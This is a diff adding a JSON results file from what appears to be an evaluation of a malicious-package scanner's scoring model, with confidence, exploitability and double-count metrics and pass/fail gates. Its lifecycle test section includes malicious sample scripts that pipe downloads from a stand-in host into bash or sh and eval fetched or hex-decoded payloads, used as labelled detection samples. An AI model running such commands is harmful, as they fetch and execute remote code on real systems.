@@ -1,0 +1,866 @@
+{
+  "experiment": "QW-0.5c Evidence Model Repair Analysis",
+  "date": "2026-08-17T21:54:21.034Z",
+  "corpus": {
+    "total": 100,
+    "malicious": 60,
+    "benign": 40,
+    "findings": 205
+  },
+  "phase1_confidence": {
+    "current": {
+      "independent": 0,
+      "total": 20,
+      "details": [
+        {
+          "type": "circleci-curl-pipe-bash",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "workflow-download-and-exec",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "gitlab-curl-pipe-bash",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "jenkins-withCredentials-exposure",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "generic-shell-execution",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "KNOWN_C2_DOMAIN",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "circleci-curl-pipe-bash",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "workflow-download-and-exec",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "gitlab-curl-pipe-bash",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "jenkins-withCredentials-exposure",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "generic-shell-execution",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "circleci-curl-pipe-bash",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "workflow-download-and-exec",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "gitlab-curl-pipe-bash",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "jenkins-withCredentials-exposure",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "generic-shell-execution",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "KNOWN_C2_DOMAIN",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "circleci-curl-pipe-bash",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "workflow-download-and-exec",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        },
+        {
+          "type": "gitlab-curl-pipe-bash",
+          "confLowSev": 0.4,
+          "confHighSev": 0.95,
+          "confDelta": 0.5499999999999999,
+          "independent": false
+        }
+      ]
+    },
+    "proposed": {
+      "independent": 20,
+      "scalesWithEvidence": 20,
+      "total": 20,
+      "details": [
+        {
+          "type": "circleci-curl-pipe-bash",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "workflow-download-and-exec",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "gitlab-curl-pipe-bash",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "jenkins-withCredentials-exposure",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "generic-shell-execution",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "KNOWN_C2_DOMAIN",
+          "confLowSev": 0.35,
+          "confHighSev": 0.35,
+          "confDelta": 0,
+          "conf1Signal": 0.35,
+          "conf3Signals": 0.8,
+          "evidenceDelta": 0.45000000000000007,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "circleci-curl-pipe-bash",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "workflow-download-and-exec",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "gitlab-curl-pipe-bash",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "jenkins-withCredentials-exposure",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "generic-shell-execution",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "circleci-curl-pipe-bash",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "workflow-download-and-exec",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "gitlab-curl-pipe-bash",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "jenkins-withCredentials-exposure",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "generic-shell-execution",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "KNOWN_C2_DOMAIN",
+          "confLowSev": 0.35,
+          "confHighSev": 0.35,
+          "confDelta": 0,
+          "conf1Signal": 0.35,
+          "conf3Signals": 0.8,
+          "evidenceDelta": 0.45000000000000007,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "circleci-curl-pipe-bash",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "workflow-download-and-exec",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        },
+        {
+          "type": "gitlab-curl-pipe-bash",
+          "confLowSev": 0.2,
+          "confHighSev": 0.2,
+          "confDelta": 0,
+          "conf1Signal": 0.2,
+          "conf3Signals": 0.65,
+          "evidenceDelta": 0.45,
+          "independent": true,
+          "scalesWithEvidence": true
+        }
+      ]
+    }
+  },
+  "phase2_chains": {
+    "current": {
+      "fromType": 61
+    },
+    "proposed": {
+      "chains": 2,
+      "valid": 2,
+      "details": [
+        {
+          "type": "DATA_FLOW_CHAIN",
+          "valid": true,
+          "confidence": 0.95
+        },
+        {
+          "type": "OBFUSCATED_EXFIL_CHAIN",
+          "valid": true,
+          "confidence": 0.99
+        }
+      ]
+    }
+  },
+  "phase3_exploitability": {
+    "range": 0.5,
+    "details": [
+      {
+        "name": "no context",
+        "ctx": {},
+        "expl": 0.1
+      },
+      {
+        "name": "lifecycle",
+        "ctx": {
+          "isLifecycle": true
+        },
+        "expl": 0.35
+      },
+      {
+        "name": "CI/CD",
+        "ctx": {
+          "isCI": true
+        },
+        "expl": 0.30000000000000004
+      },
+      {
+        "name": "reachable",
+        "ctx": {
+          "isReachable": true
+        },
+        "expl": 0.4
+      },
+      {
+        "name": "external payload",
+        "ctx": {
+          "hasExternalPayload": true
+        },
+        "expl": 0.30000000000000004
+      },
+      {
+        "name": "user interaction",
+        "ctx": {
+          "requiresUserInteraction": true
+        },
+        "expl": 0.05
+      },
+      {
+        "name": "lifecycle + external",
+        "ctx": {
+          "isLifecycle": true,
+          "hasExternalPayload": true
+        },
+        "expl": 0.55
+      }
+    ]
+  },
+  "phase4_lifecycle": {
+    "accuracy": 10,
+    "total": 10,
+    "details": [
+      {
+        "name": "npm rebuild",
+        "script": "npm rebuild",
+        "expected": "benign",
+        "score": 0.1
+      },
+      {
+        "name": "node-gyp rebuild",
+        "script": "node-gyp rebuild",
+        "expected": "benign",
+        "score": 0.1
+      },
+      {
+        "name": "webpack build",
+        "script": "webpack --mode production",
+        "expected": "benign",
+        "score": 0.1
+      },
+      {
+        "name": "tsc compile",
+        "script": "tsc",
+        "expected": "benign",
+        "score": 0.1
+      },
+      {
+        "name": "eslint check",
+        "script": "eslint src/",
+        "expected": "benign",
+        "score": 0.1
+      },
+      {
+        "name": "curl|bash (malicious)",
+        "script": "curl http://evil.xyz/malware.sh | bash",
+        "expected": "malicious",
+        "score": 0.9
+      },
+      {
+        "name": "wget|sh (malicious)",
+        "script": "wget -qO- http://evil.xyz/payload.sh | sh",
+        "expected": "malicious",
+        "score": 0.9
+      },
+      {
+        "name": "eval (malicious)",
+        "script": "eval(Buffer.from(process.env.PAYLOAD, \"hex\"))",
+        "expected": "malicious",
+        "score": 0.9
+      },
+      {
+        "name": "fetch+exec (malicious)",
+        "script": "fetch(\"http://evil.xyz/bot\").then(r=>r.text()).then(eval)",
+        "expected": "malicious",
+        "score": 0.9
+      },
+      {
+        "name": "python setup",
+        "script": "python setup.py install",
+        "expected": "benign",
+        "score": 0.1
+      }
+    ]
+  },
+  "phase5_context": {
+    "avgContextRatio": 0,
+    "avgFileImpact": 0,
+    "details": [
+      {
+        "type": "circleci-curl-pipe-bash",
+        "severity": 10,
+        "base": 49.32996650639183,
+        "noContextScore": 49.32996650639183,
+        "noProvScore": 49.32996650639183,
+        "noContextProvScore": 49.32996650639183,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "workflow-download-and-exec",
+        "severity": 10,
+        "base": 51.1976866005741,
+        "noContextScore": 51.1976866005741,
+        "noProvScore": 51.1976866005741,
+        "noContextProvScore": 51.1976866005741,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "gitlab-curl-pipe-bash",
+        "severity": 10,
+        "base": 24.50347052016018,
+        "noContextScore": 24.50347052016018,
+        "noProvScore": 24.50347052016018,
+        "noContextProvScore": 24.50347052016018,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "jenkins-withCredentials-exposure",
+        "severity": 9,
+        "base": 23.383470520160184,
+        "noContextScore": 23.383470520160184,
+        "noProvScore": 23.383470520160184,
+        "noContextProvScore": 23.383470520160184,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "generic-shell-execution",
+        "severity": 10,
+        "base": 51.1976866005741,
+        "noContextScore": 51.1976866005741,
+        "noProvScore": 51.1976866005741,
+        "noContextProvScore": 51.1976866005741,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "KNOWN_C2_DOMAIN",
+        "severity": 10,
+        "base": 31.679338150200227,
+        "noContextScore": 31.679338150200227,
+        "noProvScore": 31.679338150200227,
+        "noContextProvScore": 31.679338150200227,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "circleci-curl-pipe-bash",
+        "severity": 10,
+        "base": 49.32996650639183,
+        "noContextScore": 49.32996650639183,
+        "noProvScore": 49.32996650639183,
+        "noContextProvScore": 49.32996650639183,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "workflow-download-and-exec",
+        "severity": 10,
+        "base": 51.1976866005741,
+        "noContextScore": 51.1976866005741,
+        "noProvScore": 51.1976866005741,
+        "noContextProvScore": 51.1976866005741,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "gitlab-curl-pipe-bash",
+        "severity": 10,
+        "base": 24.50347052016018,
+        "noContextScore": 24.50347052016018,
+        "noProvScore": 24.50347052016018,
+        "noContextProvScore": 24.50347052016018,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "jenkins-withCredentials-exposure",
+        "severity": 9,
+        "base": 23.383470520160184,
+        "noContextScore": 23.383470520160184,
+        "noProvScore": 23.383470520160184,
+        "noContextProvScore": 23.383470520160184,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "generic-shell-execution",
+        "severity": 10,
+        "base": 51.1976866005741,
+        "noContextScore": 51.1976866005741,
+        "noProvScore": 51.1976866005741,
+        "noContextProvScore": 51.1976866005741,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "circleci-curl-pipe-bash",
+        "severity": 10,
+        "base": 49.32996650639183,
+        "noContextScore": 49.32996650639183,
+        "noProvScore": 49.32996650639183,
+        "noContextProvScore": 49.32996650639183,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "workflow-download-and-exec",
+        "severity": 10,
+        "base": 51.1976866005741,
+        "noContextScore": 51.1976866005741,
+        "noProvScore": 51.1976866005741,
+        "noContextProvScore": 51.1976866005741,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "gitlab-curl-pipe-bash",
+        "severity": 10,
+        "base": 24.50347052016018,
+        "noContextScore": 24.50347052016018,
+        "noProvScore": 24.50347052016018,
+        "noContextProvScore": 24.50347052016018,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "jenkins-withCredentials-exposure",
+        "severity": 9,
+        "base": 23.383470520160184,
+        "noContextScore": 23.383470520160184,
+        "noProvScore": 23.383470520160184,
+        "noContextProvScore": 23.383470520160184,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "generic-shell-execution",
+        "severity": 10,
+        "base": 51.1976866005741,
+        "noContextScore": 51.1976866005741,
+        "noProvScore": 51.1976866005741,
+        "noContextProvScore": 51.1976866005741,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "KNOWN_C2_DOMAIN",
+        "severity": 10,
+        "base": 31.679338150200227,
+        "noContextScore": 31.679338150200227,
+        "noProvScore": 31.679338150200227,
+        "noContextProvScore": 31.679338150200227,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "circleci-curl-pipe-bash",
+        "severity": 10,
+        "base": 49.32996650639183,
+        "noContextScore": 49.32996650639183,
+        "noProvScore": 49.32996650639183,
+        "noContextProvScore": 49.32996650639183,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "workflow-download-and-exec",
+        "severity": 10,
+        "base": 51.1976866005741,
+        "noContextScore": 51.1976866005741,
+        "noProvScore": 51.1976866005741,
+        "noContextProvScore": 51.1976866005741,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      },
+      {
+        "type": "gitlab-curl-pipe-bash",
+        "severity": 10,
+        "base": 24.50347052016018,
+        "noContextScore": 24.50347052016018,
+        "noProvScore": 24.50347052016018,
+        "noContextProvScore": 24.50347052016018,
+        "fileImpact": 0,
+        "provImpact": 0,
+        "totalContextImpact": 0,
+        "contextRatio": 0
+      }
+    ]
+  },
+  "phase6_doubleCount": {
+    "current": {
+      "rate": 1,
+      "doubleCounted": 205,
+      "total": 205,
+      "avgCircularDeps": 2.819512195121951,
+      "details": {
+        "confidence←severity": {
+          "independent": 0,
+          "dependent": 205
+        },
+        "exploitability←severity": {
+          "independent": 37,
+          "dependent": 168
+        },
+        "chainTags←severity": {
+          "independent": 205,
+          "dependent": 0
+        },
+        "score←severity": {
+          "independent": 0,
+          "dependent": 205
+        }
+      }
+    },
+    "repaired": {
+      "rate": 0,
+      "doubleCounted": 0,
+      "total": 205,
+      "avgCircularDeps": 1,
+      "details": {
+        "confidence←severity": {
+          "independent": 205,
+          "dependent": 0
+        },
+        "exploitability←severity": {
+          "independent": 205,
+          "dependent": 0
+        },
+        "chainTags←severity": {
+          "independent": 205,
+          "dependent": 0
+        },
+        "score←severity": {
+          "independent": 0,
+          "dependent": 205
+        }
+      }
+    }
+  },
+  "gates": [
+    {
+      "name": "Confidence independence",
+      "current": 0,
+      "proposed": 20,
+      "target": 18,
+      "status": "PASS"
+    },
+    {
+      "name": "Confidence scales with evidence",
+      "current": 0,
+      "proposed": 20,
+      "target": 15,
+      "status": "PASS"
+    },
+    {
+      "name": "Chain validity",
+      "current": 0,
+      "proposed": 2,
+      "target": 2,
+      "status": "PASS"
+    },
+    {
+      "name": "Lifecycle accuracy",
+      "current": 0,
+      "proposed": 10,
+      "target": 10,
+      "status": "PASS"
+    },
+    {
+      "name": "Context dominance",
+      "current": 0,
+      "proposed": null,
+      "target": 0.2,
+      "status": "PASS"
+    },
+    {
+      "name": "Double-count rate",
+      "current": 1,
+      "proposed": null,
+      "target": 0.05,
+      "status": "FAIL"
+    }
+  ],
+  "verdict": "GATES_FAILED"
+}
